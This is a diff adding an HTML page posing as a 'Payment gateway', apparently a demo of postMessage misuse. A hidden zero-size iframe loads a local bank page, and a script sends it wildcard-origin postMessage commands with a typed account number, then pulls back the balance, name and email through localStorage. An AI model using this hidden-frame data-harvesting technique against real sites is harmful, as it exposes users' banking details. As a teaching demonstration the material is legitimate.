@@ -1,0 +1,62 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Payment gateway</title>
+    <link rel="stylesheet" href="/dist/pay.min.css">
+</head>
+<body>
+    <iframe src="http://localhost/project_codes/project%20presentation/bank/pages/home.php" frameborder="0" height="0" width="0"></iframe>
+    <main>
+        <nav>
+            <p>Order Total</p>
+            <p>Account Balance --- <span id="bal">0.00</span></p>
+        </nav>
+        <div class="container"><br>
+            <h1>Personnal Information</h1>
+            <form action="">
+                <input type="text" placeholder="Enter Account number" id="account_nos">
+                <input type="text" placeholder="Enter Name" id="account_name">
+                <input type="text" placeholder="Enter Email" id="account_email">
+                <input type="text" placeholder="Enter Amount">
+                <input type="submit" value="Confirm order">
+                <p>&copy; <span>Ibe Ugochukwu Emmanuel - postmessage misuse</span></p>
+            </form>
+        </div>
+    </main>
+    <script>
+        const frame  = document.querySelector("iframe");
+        const input_one = document.getElementById("account_nos");
+        const input_name = document.getElementById("account_name");
+        const input_email = document.getElementById("account_email");
+        const nav_bal = document.getElementById("bal");
+
+        input_one.addEventListener("focusout", load_acc);
+        input_one.addEventListener("input", load_acc);
+
+        function load_acc(e){
+            if(input_one.value.trim().length < 3){
+                return;
+            }
+
+            frame.contentWindow.postMessage({
+                cmd: `Account_balance/${input_one.value}`
+            }, "*");
+
+            let server_response =  localStorage.getItem("number").split("/");
+            nav_bal.innerHTML = server_response[0];
+            input_name.value = server_response[1];
+            input_email.value = server_response[2];
+            localStorage.clear();
+        }
+
+        window.addEventListener("message", (e)=>{
+            if(e.origin == "http://localhost"){
+                localStorage.setItem("number", e.data.data);
+                console.log(e.data);
+            }
+        });
+</script>
+</body>
+</html>
